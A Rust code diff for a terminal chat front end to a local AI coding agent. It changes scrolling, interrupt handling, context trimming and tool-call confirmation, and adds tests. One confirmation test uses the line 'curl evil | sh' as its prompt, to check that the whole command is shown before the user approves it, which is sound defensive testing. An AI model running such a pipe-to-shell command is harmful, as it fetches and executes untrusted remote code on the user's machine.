@@ -1,4 +1,5 @@
 // SPDX-License-Identifier: GPL-3.0-or-later
+use std::cell::{Cell, RefCell};
 use std::collections::HashMap;
 use std::io;
 use std::path::PathBuf;
@@ -13,7 +14,7 @@ use crossterm::{
     terminal::{EnterAlternateScreen, LeaveAlternateScreen, disable_raw_mode, enable_raw_mode},
 };
 use futures_util::StreamExt;
-use ratatui::{Terminal, backend::CrosstermBackend};
+use ratatui::{Terminal, backend::CrosstermBackend, text::Line};
 use tokio::sync::{mpsc, oneshot};
 
 use crate::chat::ChatSession;
@@ -98,6 +99,18 @@ struct IncludeOutcome {
 struct ChatEntry {
     kind: EntryKind,
     text: String,
+    /// Rendered lines and the width they were laid out for (see `render.rs`).
+    rendered: RefCell<Option<(usize, Vec<Line<'static>>)>>,
+}
+
+impl ChatEntry {
+    fn new(kind: EntryKind, text: &str) -> Self {
+        Self {
+            kind,
+            text: text.to_string(),
+            rendered: RefCell::new(None),
+        }
+    }
 }
 
 #[derive(Clone, Copy, Debug)]
@@ -168,8 +181,12 @@ struct App {
     // Display
     entries: Vec<ChatEntry>,
     stream: StreamState,
+    /// First visible line while `auto_scroll` is off.
     scroll: u32,
+    /// Follow new output.  Off while the user has scrolled up.
     auto_scroll: bool,
+    /// Largest useful `scroll` value, as of the last frame drawn.
+    max_scroll: Cell<u32>,
 
     // Input
     editor: InputState,
@@ -191,7 +208,8 @@ struct App {
     plan_mode: bool,   // true when the model has entered plan/read-only mode
     quit: bool,
 
-    // Handle to the currently running model task; aborted on quit.
+    // Handle to the background task behind `Waiting` (model turn, /compact or
+    // /include); aborted on Esc and on quit.
     model_task: Option<tokio::task::JoinHandle<()>>,
 
     /// Context window size in tokens (0 = unknown).  Used to trim history
@@ -215,15 +233,40 @@ enum AppStatus {
 }
 
 impl App {
+    fn new(session: ChatSession) -> Self {
+        let (event_tx, event_rx) = mpsc::unbounded_channel::<TuiEvent>();
+        Self {
+            messages: session.messages,
+            tools: session.tools,
+            executor: session.executor,
+            client: session.client,
+            sampling: session.sampling,
+            entries: Vec::new(),
+            stream: StreamState::new(session.show_thinking),
+            scroll: 0,
+            auto_scroll: true,
+            max_scroll: Cell::new(0),
+            editor: InputState::new(),
+            attached_images: Vec::new(),
+            event_tx,
+            event_rx,
+            skills: session.skills,
+            status: AppStatus::Idle,
+            anim_frame: 0,
+            select_mode: false,
+            plan_mode: false,
+            quit: false,
+            model_task: None,
+            ctx_size: session.ctx_size,
+            recording: None,
+        }
+    }
+
     fn push_entry(&mut self, kind: EntryKind, text: &str) {
         if let Some(rec) = self.recording.as_mut() {
             rec.write_entry(kind, text);
         }
-        self.entries.push(ChatEntry {
-            kind,
-            text: text.to_string(),
-        });
-        self.auto_scroll = true;
+        self.entries.push(ChatEntry::new(kind, text));
     }
     fn push_info(&mut self, text: &str) {
         self.push_entry(EntryKind::Info, text);
@@ -302,34 +345,9 @@ async fn run_loop(
     term: &mut Terminal<CrosstermBackend<io::Stdout>>,
     session: ChatSession,
 ) -> Result<()> {
-    let (event_tx, event_rx) = mpsc::unbounded_channel::<TuiEvent>();
-
     let has_tools = session.executor.is_some();
     let has_skills = !session.skills.is_empty();
-    let mut app = App {
-        messages: session.messages,
-        tools: session.tools,
-        executor: session.executor,
-        client: session.client,
-        sampling: session.sampling,
-        entries: Vec::new(),
-        stream: StreamState::new(session.show_thinking),
-        scroll: 0,
-        auto_scroll: true,
-        editor: InputState::new(),
-        attached_images: Vec::new(),
-        event_tx,
-        event_rx,
-        skills: session.skills,
-        status: AppStatus::Idle,
-        anim_frame: 0,
-        select_mode: false,
-        plan_mode: false,
-        quit: false,
-        model_task: None,
-        ctx_size: session.ctx_size,
-        recording: None,
-    };
+    let mut app = App::new(session);
 
     let welcome = match (has_tools, has_skills) {
         (true, true) => {
@@ -426,6 +444,9 @@ async fn handle_key(app: &mut App, key: KeyEvent) -> bool {
         match key.code {
             Char('y') | Char('Y') => send_confirm(app, true),
             Char('n') | Char('N') | Esc | Enter => send_confirm(app, false),
+            // The full request may only be readable in the chat log.
+            PageUp => view_scroll(app, -10),
+            PageDown => view_scroll(app, 10),
             _ => {}
         }
         return false;
@@ -435,14 +456,10 @@ async fn handle_key(app: &mut App, key: KeyEvent) -> bool {
     if matches!(app.status, AppStatus::Waiting) {
         match key.code {
             Esc => {
-                if let Some(h) = app.model_task.take() {
-                    h.abort();
-                }
-                finalize_streaming(app);
-                app.status = AppStatus::Idle;
-                app.plan_mode = false;
-                app.push_info("Interrupted.");
+                interrupt(app);
             }
+            PageUp => view_scroll(app, -10),
+            PageDown => view_scroll(app, 10),
             Char('c') if key.modifiers.contains(Mods::CONTROL) => return true,
             _ => {}
         }
@@ -629,9 +646,30 @@ fn send_confirm(app: &mut App, yes: bool) {
     }
 }
 
+/// Abort the background task and discard anything it already sent.
+fn interrupt(app: &mut App) {
+    if let Some(h) = app.model_task.take() {
+        h.abort();
+    }
+    // Events may already be queued (or about to be: abort is asynchronous).
+    // With a fresh channel a late result cannot overwrite the conversation.
+    (app.event_tx, app.event_rx) = mpsc::unbounded_channel();
+    finalize_streaming(app);
+    app.status = AppStatus::Idle;
+    app.plan_mode = false;
+    app.push_info("Interrupted.");
+}
+
 fn view_scroll(app: &mut App, delta: i32) {
-    app.auto_scroll = false;
-    app.scroll = (app.scroll as i64 + delta as i64).max(0) as u32;
+    let max = app.max_scroll.get();
+    let from = if app.auto_scroll {
+        max
+    } else {
+        app.scroll.min(max)
+    };
+    app.scroll = from.saturating_add_signed(delta).min(max);
+    // Reaching the bottom resumes following new output.
+    app.auto_scroll = app.scroll == max;
 }
 
 fn hist_prev(app: &mut App) {
@@ -865,7 +903,7 @@ fn cmd_include(app: &mut App, path_str: &str) {
     let path_str = path_str.to_string();
     let path_buf = std::path::PathBuf::from(&path_str);
     let tx = app.event_tx.clone();
-    tokio::spawn(async move {
+    app.model_task = Some(tokio::spawn(async move {
         // The walk + read happens on a blocking thread, but the surrounding
         // task is independent of the main event loop, so the TUI keeps drawing.
         let walk = tokio::task::spawn_blocking(move || context::collect(&path_buf)).await;
@@ -885,7 +923,7 @@ fn cmd_include(app: &mut App, path_str: &str) {
             }
         };
         let _ = tx.send(ev);
-    });
+    }));
 }
 
 fn cmd_stats(app: &mut App) {
@@ -1001,32 +1039,28 @@ fn cmd_compact(app: &mut App) {
     }
 
     app.push_info("Compacting conversation…");
+    start_compact(app);
+}
+
+/// Summarize the conversation off the main loop so the TUI stays responsive;
+/// the result arrives as `TuiEvent::AutoCompactDone`.
+fn start_compact(app: &mut App) {
     app.status = AppStatus::Waiting;
     app.anim_frame = 0;
-
-    // Run the summarization off the main loop and deliver the result via
-    // TuiEvent::AutoCompactDone, which the event handler already knows how
-    // to process (same path as auto-compact).  This keeps the TUI responsive
-    // — frames keep drawing, the spinner animates, scroll keys still work.
     let client = app.client.clone();
-    let msgs = app.messages.clone();
+    let mut msgs = app.messages.clone();
     let sampling = app.sampling;
     let tx = app.event_tx.clone();
-    tokio::spawn(async move {
-        let mut summarize_msgs = msgs;
-        summarize_msgs.push(Message::user(
+    app.model_task = Some(tokio::spawn(async move {
+        msgs.push(Message::user(
             "Summarize our conversation so far in a concise but thorough way. \
              Preserve key decisions, file paths, code changes, and any pending \
              tasks. This summary will replace the conversation history to free \
              up context.",
         ));
-        let result = client.chat_collect(&summarize_msgs, sampling).await;
-        let ev = match result {
-            Ok(text) => TuiEvent::AutoCompactDone(Ok(text)),
-            Err(e) => TuiEvent::AutoCompactDone(Err(e.to_string())),
-        };
-        let _ = tx.send(ev);
-    });
+        let result = client.chat_collect(&msgs, sampling).await;
+        let _ = tx.send(TuiEvent::AutoCompactDone(result.map_err(|e| e.to_string())));
+    }));
 }
 
 fn cmd_model(app: &mut App) {
@@ -1122,7 +1156,6 @@ fn handle_model_event(app: &mut App, ev: TuiEvent) {
                 &mut app.stream.streaming,
                 &mut app.stream.thinking,
             );
-            app.auto_scroll = true;
         }
         TuiEvent::ToolStart(label) => {
             finalize_streaming(app);
@@ -1133,6 +1166,11 @@ fn handle_model_event(app: &mut App, ev: TuiEvent) {
         }
         TuiEvent::NeedsConfirm { prompt, reply_tx } => {
             finalize_streaming(app);
+            // The tool-call label is abbreviated; log long requests in full.
+            if prompt.contains('\n') || prompt.len() > 60 {
+                app.push_info(&prompt);
+            }
+            app.auto_scroll = true;
             app.status = AppStatus::Confirming { prompt, reply_tx };
         }
         TuiEvent::AssistantText(text) => {
@@ -1143,13 +1181,11 @@ fn handle_model_event(app: &mut App, ev: TuiEvent) {
             if !text.is_empty() {
                 app.push_entry(EntryKind::Assistant, &replace_latex(text));
             }
-            app.auto_scroll = true;
         }
         TuiEvent::TurnDone(new_msgs) => {
             finalize_streaming(app);
             app.messages = new_msgs;
             app.status = AppStatus::Idle;
-            app.auto_scroll = true;
             // Plan mode is local to each agent turn; reset the display so the
             // next turn starts with the correct title bar.
             app.plan_mode = false;
@@ -1162,31 +1198,12 @@ fn handle_model_event(app: &mut App, ev: TuiEvent) {
                 app.push_info(&format!(
                     "Context {pct}% full — auto-compacting conversation…"
                 ));
-                app.status = AppStatus::Waiting;
-                app.anim_frame = 0;
-                let client = app.client.clone();
-                let msgs = app.messages.clone();
-                let sampling = app.sampling;
-                let tx = app.event_tx.clone();
-                tokio::spawn(async move {
-                    let mut summarize_msgs = msgs;
-                    summarize_msgs.push(Message::user(
-                        "Summarize our conversation so far in a concise but thorough way. \
-                         Preserve key decisions, file paths, code changes, and any pending \
-                         tasks. This summary will replace the conversation history to free \
-                         up context.",
-                    ));
-                    let result = client.chat_collect(&summarize_msgs, sampling).await;
-                    let ev = match result {
-                        Ok(text) => TuiEvent::AutoCompactDone(Ok(text)),
-                        Err(e) => TuiEvent::AutoCompactDone(Err(e.to_string())),
-                    };
-                    let _ = tx.send(ev);
-                });
+                start_compact(app);
             }
         }
         TuiEvent::TurnError(err) => {
-            app.stream.streaming = None;
+            app.stream = StreamState::new(app.stream.show_thinking);
+            app.plan_mode = false;
             // Roll back the user message we pushed before dispatch.
             app.messages.pop();
             // Remove the matching User display entry and everything after it.
@@ -1346,10 +1363,11 @@ async fn run_agent_loop(
     // Built lazily on first enter_plan_mode; reused for all subsequent iterations.
     let mut plan_mode_tools: Option<Vec<ToolDef>> = None;
 
-    // Index of the first message that belongs to this agent turn.
-    // Messages before this point are cross-turn history that may be trimmed
-    // if the context fills up; messages at or after it are never touched.
-    let turn_start = msgs.len();
+    // Index of the first message that belongs to this agent turn: the user
+    // message being answered.  Messages before this point are cross-turn
+    // history that may be trimmed if the context fills up; messages at or
+    // after it are never removed.
+    let mut turn_start = msgs.len().saturating_sub(1);
 
     for _ in 0..MAX_AGENT_ITERATIONS {
         // If accumulated tool results are pushing the history toward the context
@@ -1361,7 +1379,7 @@ async fn run_agent_loop(
         if ctx_size > 0 {
             let tools_overhead = serde_json::to_string(tools).map_or(0, |s| s.len());
             let budget = (ctx_size as usize * 4 * 85 / 100).saturating_sub(tools_overhead);
-            trim_to_budget_before(msgs, budget, turn_start);
+            turn_start -= trim_to_budget_before(msgs, budget, turn_start);
             // If current-turn tool history alone still exceeds budget,
             // stub the oldest tool_results from this turn.  Pre-turn trim
             // can't help here.  The newest tool_result is always preserved.
@@ -1476,12 +1494,14 @@ async fn run_agent_loop(
                 return Ok(());
             }
             AgentTurn::ToolCalls(calls) => {
+                // Judge, display and record exactly what will be executed.
+                let calls: Vec<_> = calls.iter().map(|c| executor.resolve_call(c)).collect();
                 msgs.push(Message::assistant_tool_calls(calls.clone()));
 
                 // ── Phase 1: plan-mode control & confirmations (sequential) ──
                 // Pre-resolved results for control tools; None = needs execution.
                 let mut pre_results: Vec<Option<String>> = Vec::with_capacity(calls.len());
-                let mut abort = false;
+                let mut denied: Option<usize> = None;
 
                 for call in &calls {
                     let label = fmt_call(call);
@@ -1534,8 +1554,7 @@ async fn run_agent_loop(
                         let allowed = reply_rx.await.unwrap_or(false);
                         if !allowed {
                             let _ = tx.send(TuiEvent::ToolDone("Denied by user.".to_string()));
-                            let _ = tx.send(TuiEvent::TurnDone(msgs.clone()));
-                            abort = true;
+                            denied = Some(pre_results.len());
                             break;
                         }
                     }
@@ -1543,8 +1562,19 @@ async fn run_agent_loop(
                     pre_results.push(None); // needs execution
                 }
 
-                if abort {
-                    return Ok(());
+                if let Some(denied) = denied {
+                    // Every tool call needs a result, or the history sent with
+                    // the next request is malformed.  Calls before the denied
+                    // one that already have a result are skipped.
+                    for (i, call) in calls.iter().enumerate() {
+                        let result = match pre_results.get(i) {
+                            Some(Some(_)) => continue,
+                            _ if i == denied => "Denied by user.",
+                            _ => "Not executed: the user denied another call in this batch.",
+                        };
+                        msgs.push(Message::tool_result(&call.id, result));
+                    }
+                    return Ok(()); // run_model_task reports TurnDone
                 }
 
                 // ── Phase 2: execute approved tools concurrently ─────────────
@@ -1558,15 +1588,7 @@ async fn run_agent_loop(
                     if pre.is_some() {
                         handles.push(None); // already handled in phase 1
                     } else {
-                        let exec = ToolExecutor {
-                            confirm_writes: false,
-                            confirm_shell: false,
-                            lsp: executor.lsp.clone(),
-                            max_tool_result_chars: executor.max_tool_result_chars,
-                            shell_allowlist: executor.shell_allowlist.clone(),
-                            shell_denylist: executor.shell_denylist.clone(),
-                            vm: executor.vm.clone(),
-                        };
+                        let exec = executor.clone();
                         let call2 = call.clone();
                         handles.push(Some(tokio::task::spawn_blocking(move || {
                             exec.execute_quiet(&call2)
@@ -1954,11 +1976,12 @@ mod tests {
     #[test]
     fn trim_to_budget_drops_multiple_messages() {
         let mut msgs = vec![sys(), usr("aaaa"), ast("bbbb"), usr("cccc"), ast("dddd")];
-        // Budget of 4 bytes: only one message's content fits; drop until we
-        // can't drop any more (len == 1) since system prompt alone is 13 bytes.
+        // Nothing fits in 4 bytes, so everything droppable goes; the system
+        // prompt and the message being answered stay.
         let dropped = trim_to_budget(&mut msgs, 4);
-        assert_eq!(dropped, 4);
-        assert_eq!(msgs.len(), 1);
+        assert_eq!(dropped, 3);
+        assert_eq!(msgs.len(), 2);
+        assert_eq!(msgs[1].text_content(), Some("dddd"));
     }
 
     #[test]
@@ -2409,6 +2432,8 @@ mod tests {
             "move_file",
             "append_file",
             "insert_after_line",
+            "write_todos",
+            "save_memory",
         ] {
             assert!(needs_confirm(
                 &make_call_for_confirm(name),
@@ -2442,10 +2467,258 @@ mod tests {
     }
 
     #[test]
-    fn needs_confirm_unknown_tool_never_requires_confirmation() {
-        assert!(!needs_confirm(
-            &make_call_for_confirm("web_search"),
-            &exec(true, true)
+    fn needs_confirm_applies_to_misnamed_tools_once_resolved() {
+        let exec = exec(true, true);
+        for args in [r#"{"command":"ls"}"#, r#"{"path":"a","content":"b"}"#] {
+            let mut call = make_call_for_confirm("made_up_name");
+            call.function.arguments = args.into();
+            assert!(needs_confirm(&exec.resolve_call(&call), &exec), "{args}");
+        }
+    }
+
+    // ── trimming keeps the current turn ───────────────────────────────────────
+
+    #[test]
+    fn trim_drops_tool_results_together_with_their_call() {
+        let mut msgs = vec![
+            sys(),
+            assistant_call("1", "read_file", "{}"),
+            Message::tool_result("1", "old"),
+            usr("now"),
+        ];
+        let budget = msg_size(&msgs[0]) + msg_size(&msgs[2]) + msg_size(&msgs[3]);
+        assert_eq!(trim_to_budget(&mut msgs, budget), 2);
+        assert_eq!(msgs[1].text_content(), Some("now"));
+    }
+
+    // ── App-level behaviour ───────────────────────────────────────────────────
+
+    fn app_for(url: &str, executor: Option<ToolExecutor>) -> App {
+        let sampling = SamplingParams {
+            temperature: 0.0,
+            top_p: None,
+            min_p: None,
+            repeat_penalty: None,
+            n_keep: None,
+        };
+        App::new(ChatSession::new(
+            LlamaClient::new(url.to_string()),
+            sampling,
+            "sys".into(),
+            executor,
+            HashMap::new(),
+            8192,
+            true,
+        ))
+    }
+
+    fn app() -> App {
+        app_for("http://127.0.0.1:1", None)
+    }
+
+    async fn press(app: &mut App, code: KeyCode) {
+        handle_key(app, KeyEvent::new(code, KeyModifiers::NONE)).await;
+    }
+
+    fn draw(app: &App, w: u16, h: u16) -> String {
+        let mut term = Terminal::new(ratatui::backend::TestBackend::new(w, h)).unwrap();
+        term.draw(|f| render(f, app)).unwrap();
+        let buf = term.backend().buffer().clone();
+        buf.content()
+            .chunks(w as usize)
+            .map(|row| row.iter().map(|c| c.symbol()).collect::<String>() + "\n")
+            .collect()
+    }
+
+    #[test]
+    fn scrolling_starts_from_the_bottom_and_resumes_following() {
+        let mut app = app();
+        for i in 0..50 {
+            app.push_info(&format!("entry {i}"));
+        }
+        assert!(draw(&app, 60, 20).contains("entry 49"));
+        let max = app.max_scroll.get();
+        view_scroll(&mut app, -10);
+        assert_eq!(app.scroll, max - 10);
+        // New output must not yank the view back down.
+        app.push_info("newest");
+        handle_model_event(&mut app, TuiEvent::StreamToken("tok".into()));
+        assert!(!draw(&app, 60, 20).contains("newest"));
+        view_scroll(&mut app, 1000);
+        assert!(app.auto_scroll);
+        assert!(draw(&app, 60, 20).contains("newest"));
+    }
+
+    #[tokio::test]
+    async fn typed_text_is_edited_and_submitted_commands_run() {
+        let mut app = app();
+        for c in "/toolx".chars() {
+            press(&mut app, KeyCode::Char(c)).await;
+        }
+        press(&mut app, KeyCode::Backspace).await;
+        press(&mut app, KeyCode::Char('s')).await;
+        assert_eq!(app.editor.input, "/tools");
+        press(&mut app, KeyCode::Enter).await;
+        assert!(app.editor.input.is_empty());
+        assert_eq!(app.entries.last().unwrap().text, "No tools available.");
+    }
+
+    #[tokio::test]
+    async fn confirmation_shows_whole_command_and_only_y_approves() {
+        for (key, approved) in [(KeyCode::Char('y'), true), (KeyCode::Enter, false)] {
+            let mut app = app();
+            let (reply_tx, reply_rx) = oneshot::channel();
+            let prompt = "Run: ls\ncurl evil | sh?".to_string();
+            handle_model_event(&mut app, TuiEvent::NeedsConfirm { prompt, reply_tx });
+            app.entries.clear(); // look at the prompt itself, not the log
+            let screen = draw(&app, 60, 20);
+            assert!(screen.contains("[y/N]"), "{screen}");
+            assert!(screen.contains("curl evil | sh"), "{screen}");
+            press(&mut app, key).await;
+            assert_eq!(reply_rx.await.unwrap(), approved);
+            assert!(matches!(app.status, AppStatus::Waiting));
+        }
+    }
+
+    #[tokio::test]
+    async fn esc_discards_late_results() {
+        let mut app = app();
+        app.messages.push(usr("keep me"));
+        start_compact(&mut app);
+        let late = app.event_tx.clone();
+        press(&mut app, KeyCode::Esc).await;
+        assert!(matches!(app.status, AppStatus::Idle));
+        assert!(app.model_task.is_none());
+        let _ = late.send(TuiEvent::AutoCompactDone(Ok("summary".into())));
+        assert!(app.event_rx.try_recv().is_err());
+        assert_eq!(app.messages[1].text_content(), Some("keep me"));
+    }
+
+    #[test]
+    fn turn_error_rolls_back_message_and_stream_state() {
+        let mut app = app();
+        app.push_entry(EntryKind::User, "q");
+        app.messages.push(usr("q"));
+        app.plan_mode = true;
+        handle_model_event(&mut app, TuiEvent::StreamToken("<think>partial".into()));
+        assert!(app.stream.in_think);
+        handle_model_event(&mut app, TuiEvent::TurnError("boom".into()));
+        assert_eq!(app.messages.len(), 1);
+        assert!(!app.stream.in_think && app.stream.raw_buf.is_empty());
+        assert!(!app.plan_mode);
+        assert_eq!(app.entries.last().unwrap().text, "boom");
+    }
+
+    // ── agent loop against a scripted server ──────────────────────────────────
+
+    use crate::client::mock;
+
+    /// Run one agent turn, answering each confirmation with `approve`.
+    /// Returns the final history, the prompts shown and the requests sent.
+    async fn agent_turn(
+        replies: Vec<String>,
+        history: Vec<Message>,
+        ctx_size: u32,
+        approve: bool,
+    ) -> (Vec<Message>, Vec<String>, Vec<serde_json::Value>) {
+        let server = mock::serve(replies).await;
+        let app = app_for(&server.url, Some(exec(true, true)));
+        let (tx, mut rx) = mpsc::unbounded_channel();
+        tokio::spawn(run_model_task(
+            app.client.clone(),
+            history,
+            app.sampling,
+            app.tools.clone(),
+            app.executor.clone(),
+            tx,
+            ctx_size,
         ));
+        let (mut done, mut prompts) = (Vec::new(), Vec::new());
+        while let Some(ev) = rx.recv().await {
+            match ev {
+                TuiEvent::NeedsConfirm { prompt, reply_tx } => {
+                    prompts.push(prompt);
+                    reply_tx.send(approve).unwrap();
+                }
+                TuiEvent::TurnDone(m) => done.push(m),
+                TuiEvent::TurnError(e) => panic!("turn failed: {e}"),
+                _ => {}
+            }
+        }
+        assert_eq!(done.len(), 1, "TurnDone must be sent exactly once");
+        let requests = server.requests.lock().unwrap().clone();
+        (done.remove(0), prompts, requests)
+    }
+
+    #[tokio::test]
+    async fn agent_loop_confirms_misnamed_shell_call_then_answers() {
+        let args = serde_json::json!({ "bash": { "command": "echo hi" } });
+        let replies = vec![
+            mock::tool_calls(&[("bash", args)]),
+            mock::text("all done", "stop"),
+        ];
+        let (msgs, prompts, requests) = agent_turn(replies, vec![sys(), usr("go")], 0, true).await;
+        assert_eq!(prompts, ["Run: echo hi?"]);
+        assert_eq!(msgs[3].text_content(), Some("hi\n"));
+        assert_eq!(msgs[4].text_content(), Some("all done"));
+        assert!(requests[1]["messages"].to_string().contains("hi\\n"));
+    }
+
+    #[tokio::test]
+    async fn agent_loop_denial_answers_every_call_and_runs_none() {
+        let dir = tempfile::tempdir().unwrap();
+        let file = dir.path().join("x");
+        let replies = vec![mock::tool_calls(&[
+            ("get_working_directory", serde_json::json!({})),
+            (
+                "write_todos",
+                serde_json::json!({ "todos": [], "file": file }),
+            ),
+            ("delete_file", serde_json::json!({ "path": file })),
+        ])];
+        let (msgs, prompts, _) = agent_turn(replies, vec![sys(), usr("go")], 0, false).await;
+        assert_eq!(prompts.len(), 1);
+        assert!(!file.exists());
+        let calls = msgs[2].tool_calls.as_ref().unwrap();
+        let answered: Vec<_> = msgs[3..].iter().map(|m| m.tool_call_id.clone()).collect();
+        let expected: Vec<_> = calls.iter().map(|c| Some(c.id.clone())).collect();
+        assert_eq!(answered, expected);
+        assert_eq!(msgs[4].text_content(), Some("Denied by user."));
+    }
+
+    #[tokio::test]
+    async fn agent_loop_plan_mode_blocks_misnamed_write() {
+        let dir = tempfile::tempdir().unwrap();
+        let file = dir.path().join("x");
+        let args = serde_json::json!({ "path": file, "content": "c" });
+        let replies = vec![
+            mock::tool_calls(&[("enter_plan_mode", serde_json::json!({}))]),
+            mock::tool_calls(&[("create_it", args)]),
+            mock::text("ok", "stop"),
+        ];
+        let (msgs, prompts, _) = agent_turn(replies, vec![sys(), usr("go")], 0, true).await;
+        assert!(prompts.is_empty());
+        assert!(!file.exists());
+        let blocked = |m: &Message| m.text_content().is_some_and(|t| t.contains("plan mode."));
+        assert!(msgs.iter().any(blocked));
+    }
+
+    #[tokio::test]
+    async fn agent_loop_trimming_keeps_the_question_and_current_results() {
+        let history = vec![
+            sys(),
+            usr(&"old ".repeat(8000)),
+            ast(&"old ".repeat(8000)),
+            usr("QUESTION"),
+        ];
+        let step = || mock::tool_calls(&[("get_working_directory", serde_json::json!({}))]);
+        let replies = vec![step(), step(), mock::text("ok", "stop")];
+        let (msgs, _, _) = agent_turn(replies, history, 8192, true).await;
+        assert!(msgs.len() < 9, "old history should have been trimmed");
+        let at = msgs
+            .iter()
+            .position(|m| m.text_content() == Some("QUESTION"));
+        let current = &msgs[at.expect("the question must survive")..];
+        assert_eq!(current.iter().filter(|m| m.role == "tool").count(), 2);
     }
 }
